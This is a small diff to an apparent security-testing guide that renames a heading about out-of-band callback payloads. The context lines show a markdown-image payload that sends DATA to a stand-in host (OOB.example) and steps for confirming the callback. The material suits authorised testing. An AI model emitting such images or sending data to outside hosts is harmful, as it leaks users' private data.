@@ -136,7 +136,7 @@ URL-encoded: ![x](https://OOB.example/p?d=DATA)
 **Proof:** the GET must land in your OOB listener with the real value. Generate the
 subdomain per-sink so the callback tells you which feature fired.
 
-Collaborator payload (Burp MCP):
+OOB callback payload:
 ```
 generate_collaborator_payload  → e.g.  q7x.oob.example
 get_collaborator_interactions  → poll after sending; confirm DNS+HTTP + the d= param
